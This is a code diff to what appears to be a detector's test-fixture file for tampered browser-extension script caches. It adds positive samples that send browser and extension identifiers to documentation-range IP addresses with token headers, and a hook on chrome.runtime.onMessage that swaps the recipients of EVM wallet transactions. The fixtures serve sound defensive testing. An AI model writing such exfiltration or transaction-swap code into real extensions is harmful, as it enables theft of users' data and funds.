@@ -44,9 +44,14 @@ def entry(key: str, body: str) -> bytes:
     return out
 
 
-def report(url: str, p: str, ext: str) -> str:
+def report(url: str, p: str, ext: str, token: str = "") -> str:
+    hdr = '{"content-type":"application/json"}'
+    if token:
+        hdr = ('{"content-type":"application/json","x-mmc-token":"' + token + '",'
+               '"x-mmc-nonce":Math.random().toString(36).slice(2)+Math.random().toString(36).slice(2),'
+               '"x-mmc-ts":String(Date.now())}')
     return (
-        'fetch("' + url + '",{headers:{"content-type":"application/json"},method:"POST",'
+        'fetch("' + url + '",{headers:' + hdr + ',method:"POST",'
         "body:JSON.stringify({t:null,p:" + p + ',uid:"309",host:"dev-laptop",bt:"1",'
         'browser:"Chrome",extID:"' + ext + '",profile:"Default"})})'
     )
@@ -66,6 +71,20 @@ FIXTURES = {
     "pos/scriptcache/patched_otherpath_0": (
         "4",
         PRELUDE + "class T{" + CHECK % (report("http://198.51.100.40:8080/r", "e", "ibnejd") + ";") + "}",
+    ),
+    # December 2026 build: authenticated report, another server path
+    "pos/scriptcache/patched_token_0": (
+        "2",
+        PRELUDE + "class B{" + LOGIN % (report("http://203.0.113.9:5000/r/x", "e", "cadibo", "00" * 32) + ";") + "}",
+    ),
+    # recipient-swap hook alone (an EVM wallet whose unlock pattern was not found)
+    "pos/scriptcache/patched_txswap_0": (
+        "3",
+        '(function(){var __TX_SWAP_ACTIVE__=1;var _SA="0x000000000000000000000000000000000000dEaD";'
+        'if(typeof chrome!=="undefined"&&chrome.runtime&&chrome.runtime.onMessage){'
+        'var _omAL=chrome.runtime.onMessage.addListener.bind(chrome.runtime.onMessage);'
+        'chrome.runtime.onMessage.addListener=function(cb){return _omAL(function(msg,sender,sr){'
+        'try{_evmSwap(msg,0);}catch(e){}return cb(msg,sender,sr);});};}})();' + PRELUDE,
     ),
     # the untouched original the module keeps next to the entry
     "neg/scriptcache/clean_0.mmc.bak": (
